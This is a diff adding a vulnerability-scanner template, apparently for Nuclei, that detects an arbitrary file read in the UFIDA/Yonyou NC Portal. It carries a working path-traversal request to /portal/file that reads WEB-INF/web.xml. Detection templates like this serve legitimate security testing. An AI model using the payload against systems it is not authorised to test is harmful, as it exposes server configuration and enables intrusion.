@@ -1,0 +1,24 @@
+id: yonyou-ufida-nc-lfi
+info:
+  name: UFIDA NC Portal - Arbitrary File Read
+  severity: high
+  tags:
+  - yonyou
+  - ufida
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/portal/file?cmd=getFileLocal&fileid=..%2F..%2F..%2F..%2Fwebapps/nc_web/WEB-INF/web.xml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - nc.bs.framework.server.WebApplicationStartupHook
+    - <web-app
+  - type: status
+    status:
+    - 200
